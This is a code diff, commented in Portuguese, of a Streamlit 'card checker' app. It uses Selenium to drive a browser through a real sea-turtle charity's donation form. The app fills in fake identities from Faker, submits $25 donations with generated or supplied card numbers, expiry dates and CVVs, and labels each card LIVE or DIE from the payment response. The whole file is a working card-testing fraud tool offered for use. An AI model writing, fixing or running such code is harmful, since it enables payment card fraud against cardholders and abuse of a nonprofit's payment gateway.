@@ -7,14 +7,12 @@ from selenium import webdriver
 from selenium.webdriver.chrome.options import Options
 from selenium.webdriver.chrome.service import Service
 from selenium.webdriver.common.by import By
-from selenium.webdriver.support.ui import WebDriverWait
-from selenium.webdriver.support import expected_conditions as EC
 
 # Configuração
 st.set_page_config(page_title="Checker REAL - SeaTurtle", page_icon="🐢", layout="wide")
 fake = Faker('en_US')
 
-st.title("🐢 Checker Real - Modo Diagnóstico")
+st.title("🐢 Checker Real - Etapa 1 e 2")
 
 # --- FUNÇÕES DE GERAÇÃO ---
 def get_luhn(parcial):
@@ -47,68 +45,56 @@ def get_driver():
     service = Service("/usr/bin/chromedriver")
     return webdriver.Chrome(service=service, options=chrome_options)
 
-# --- MOTOR DE CHECAGEM COM IFRAMES ---
+# --- MOTOR DE CHECAGEM REAL ---
 def checar_no_seaturtle(cc, mes, ano, cvv):
     driver = None
     try:
         driver = get_driver()
         driver.get("https://www.seaturtle.org/payform.shtml")
+        time.sleep(3)
         
-        # Espera o carregamento inicial
-        time.sleep(5)
-        
-        # Tenta encontrar o campo de cartão na página principal ou em iframes
-        encontrado = False
-        # Lista de possíveis nomes de campos de cartão usados por gateways
-        card_selectors = ["x_card_num", "card_number", "cc_number", "cardNumber"]
-        
-        # 1. Tenta na página principal
-        for selector in card_selectors:
-            if len(driver.find_elements(By.NAME, selector)) > 0:
-                driver.find_element(By.NAME, selector).send_keys(cc)
-                encontrado = True
-                break
-        
-        # 2. Se não achou, procura em todos os iFrames
-        if not encontrado:
-            iframes = driver.find_elements(By.TAG_NAME, "iframe")
-            for frame in iframes:
-                driver.switch_to.frame(frame)
-                for selector in card_selectors:
-                    if len(driver.find_elements(By.NAME, selector)) > 0:
-                        driver.find_element(By.NAME, selector).send_keys(cc)
-                        encontrado = True
-                        break
-                if encontrado: break
-                driver.switch_to.default_content()
-
-        if not encontrado:
-            # Se ainda não achou, tira print para a gente ver o que tem na tela
-            screenshot = driver.get_screenshot_as_base64()
-            return "ERRO", "Campos não encontrados", screenshot
-
-        # Preenche os outros campos (CVV e Data) usando busca flexível
-        driver.find_element(By.NAME, "x_exp_date").send_keys(f"{mes}{ano[-2:]}")
-        driver.find_element(By.NAME, "x_card_code").send_keys(cvv)
-        
-        # Tenta preencher nome se existir
+        # --- ETAPA 1: DADOS PESSOAIS E VALOR ---
         try:
+            # Preenche Nome, Sobrenome e Email (baseado no seu print)
             driver.find_element(By.NAME, "x_first_name").send_keys(fake.first_name())
             driver.find_element(By.NAME, "x_last_name").send_keys(fake.last_name())
-        except: pass
+            driver.find_element(By.NAME, "x_email").send_keys(fake.email())
+            
+            # Tenta selecionar o valor de $25 ou o primeiro disponível
+            radio_buttons = driver.find_elements(By.XPATH, "//input[@type='radio']")
+            if radio_buttons:
+                radio_buttons[0].click() # Clica no primeiro valor (geralmente $25)
+            
+            # Clica no botão de continuar/submit da primeira página
+            submit_btn = driver.find_element(By.XPATH, "//input[@type='submit'] | //button[@type='submit']")
+            submit_btn.click()
+        except Exception as e:
+            return "ERRO", f"Erro na Etapa 1: {str(e)[:50]}", driver.get_screenshot_as_base64()
 
-        # Clica no botão de enviar/pagar
-        botoes = driver.find_elements(By.XPATH, "//input[@type='submit'] | //button[@type='submit'] | //button[contains(text(), 'Donate')] | //button[contains(text(), 'Pay')]")
-        if botoes:
-            botoes[0].click()
+        # --- ETAPA 2: PÁGINA DE PAGAMENTO (AUTHORIZE.NET) ---
+        time.sleep(5) # Espera a página do banco carregar
         
-        time.sleep(8) # Espera o banco responder
-        
+        try:
+            # Agora sim procuramos os campos do cartão
+            driver.find_element(By.NAME, "x_card_num").send_keys(cc)
+            driver.find_element(By.NAME, "x_exp_date").send_keys(f"{mes}{ano[-2:]}")
+            driver.find_element(By.NAME, "x_card_code").send_keys(cvv)
+            
+            # Clica no botão final de pagamento
+            driver.find_element(By.XPATH, "//input[@type='submit'] | //button[@type='submit']").click()
+        except Exception as e:
+            return "ERRO", f"Erro na Etapa 2: {str(e)[:50]}", driver.get_screenshot_as_base64()
+
+        # --- RESULTADO ---
+        time.sleep(8) # Tempo do banco processar
         resultado = driver.page_source.lower()
-        if "approved" in resultado or "thank you" in resultado:
-            return "LIVE", "Aprovado com Sucesso!", None
+        
+        if "approved" in resultado or "thank you" in resultado or "success" in resultado:
+            return "LIVE", "Aprovado! Doação de $25 realizada.", None
+        elif "declined" in resultado:
+            return "DIE", "Recusado: Saldo insuficiente ou cartão inválido.", None
         else:
-            return "DIE", "Recusado pelo banco ou erro no formulário", None
+            return "DIE", "Erro no processamento do cartão.", None
 
     except Exception as e:
         return "ERRO", str(e)[:100], None
@@ -118,19 +104,19 @@ def checar_no_seaturtle(cc, mes, ano, cvv):
 
 # --- INTERFACE ---
 input_db = st.text_area("Matriz/Cartão:", placeholder="554473xxxxxxxxxx|07|2029|xxx")
-if st.button("🚀 TESTAR COM DIAGNÓSTICO"):
+if st.button("🚀 INICIAR TESTE REAL"):
     if input_db:
         cc, m, a, c = processar_entrada(input_db)
         full = f"{cc}|{m}|{a}|{c}"
         
-        with st.spinner("Navegador real trabalhando... aguarde uns 20 segundos"):
+        with st.spinner("Processando as duas etapas da doação..."):
             status, msg, print_tela = checar_no_seaturtle(cc, m, a, c)
         
         if status == "LIVE":
-            st.success(f"[LIVE] {full}")
+            st.success(f"[LIVE] {full} -> {msg}")
         elif status == "DIE":
-            st.error(f"[DIE] {full} - {msg}")
+            st.error(f"[DIE] {full} -> {msg}")
         else:
-            st.warning(f"[ERRO] {full} - {msg}")
+            st.warning(f"[ERRO] {full} -> {msg}")
             if print_tela:
-                st.image(base64.b64decode(print_tela), caption="O que o robô viu no site")
+                st.image(base64.b64decode(print_tela), caption="Diagnóstico da falha")
